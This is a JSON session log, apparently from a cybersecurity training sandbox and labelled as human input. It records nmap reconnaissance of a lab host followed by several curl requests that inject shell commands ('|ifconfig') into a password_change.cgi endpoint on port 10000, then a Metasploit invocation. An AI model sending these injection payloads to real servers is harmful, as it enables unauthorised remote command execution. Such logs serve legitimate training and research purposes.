@@ -1,0 +1,182 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-05-04_sandbox-664-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1651659129.047,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "ping 172.18.1.5",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap 172.18.1.5",
+   "t_start": 125.7350001335144,
+   "t_enter": 125.7350001335144,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "cat etc/services",
+   "t_start": 177.81900000572205,
+   "t_enter": 177.81900000572205,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "cat /etc/services",
+   "t_start": 190.22000002861023,
+   "t_enter": 190.22000002861023,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "egrep -w '22/(tcp)' /etc/services",
+   "t_start": 257.6050000190735,
+   "t_enter": 257.6050000190735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "nmap 172.18.1.5",
+   "t_start": 293.75999999046326,
+   "t_enter": 293.75999999046326,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "egrep -w '1000/(tcp)' /etc/services",
+   "t_start": 314.6119999885559,
+   "t_enter": 314.6119999885559,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "egrep -w '1000/(snet-sensor-mgmt)' /etc/services",
+   "t_start": 328.54299998283386,
+   "t_enter": 328.54299998283386,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "egrep -w '10000/(snet-sensor-mgmt)' /etc/services",
+   "t_start": 336.9170000553131,
+   "t_enter": 336.9170000553131,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "nmap -sV -0  172.18.1.5",
+   "t_start": 491.4690001010895,
+   "t_enter": 491.4690001010895,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "nmap -sV -O  172.18.1.5",
+   "t_start": 496.5380001068115,
+   "t_enter": 496.5380001068115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "sudo nmap -sV -O  172.18.1.5",
+   "t_start": 573.6160001754761,
+   "t_enter": 573.6160001754761,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "curl http://172.18.1.5:10000/password_change.cgi -d 'user=root&pam=&expired=2|ifconfig&old=foo&new1=bar&new2=bar'",
+   "t_start": 1582.151999950409,
+   "t_enter": 1582.151999950409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "curl https://172.18.1.5:10000/password_change.cgi -d 'user=root&pam=&expired=2|ifconfig&old=foo&new1=bar&new2=bar'",
+   "t_start": 1611.715000152588,
+   "t_enter": 1611.715000152588,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "curl http://172.18.1.5:10000/password_change.cgi -d 'user=root&pam=&expired=2|ifconfig&old=foo&new1=bar&new2=bar' -H\"Referer: http://172.18.1.5:10000\"",
+   "t_start": 1720.973000049591,
+   "t_enter": 1720.973000049591,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "curl http://172.18.1.5:10000/password_change.cgi -d 'user=root&pam=&expired=2|ifconfig&old=foo&new1=bar&new2=bar' -H\"Referer: http://172.18.1.5:10000\"",
+   "t_start": 1787.505000114441,
+   "t_enter": 1787.505000114441,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "curl http://172.18.1.5:10000/password_reset.cgi -d 'user=root&pam&expired&old=wrong|ifconfig&new1=bar&new2=bar' -H \"Referer:http://172.18.1.5:10000\"",
+   "t_start": 2161.742000102997,
+   "t_enter": 2161.742000102997,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "curl http://172.18.1.5:10000/password_change.cgi -d 'user=root&pam=&expired=2|ifconfig&old=foo&new1=bar&new2=bar' -H\"Referer: http://172.18.1.5:10000\"",
+   "t_start": 2200.9110000133514,
+   "t_enter": 2200.9110000133514,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "msfconsole search",
+   "t_start": 2864.1790001392365,
+   "t_enter": 2864.1790001392365,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
